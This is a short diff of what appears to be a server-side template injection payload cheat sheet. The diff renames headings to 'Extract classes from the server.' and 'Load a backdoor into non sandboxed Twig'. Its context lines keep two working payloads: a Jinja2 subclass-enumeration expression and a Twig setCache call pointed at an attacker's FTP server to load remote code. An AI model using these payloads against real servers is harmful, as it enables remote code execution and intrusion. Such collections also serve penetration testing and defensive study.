@@ -10,7 +10,7 @@ Renders as:
 7777777
 ```
 
-### POC
+### Extract classes from the server.
 
 ```
 {{ [].class.base.subclasses() }} # get all classes
@@ -30,7 +30,7 @@ Renders as:
 49
 ```
 
-### POC non sandboxed Twig
+### Load a backdoor into non sandboxed Twig
 
 ```
 {{_self.env.setCache("ftp://<your-FTP-server>:2121")}}
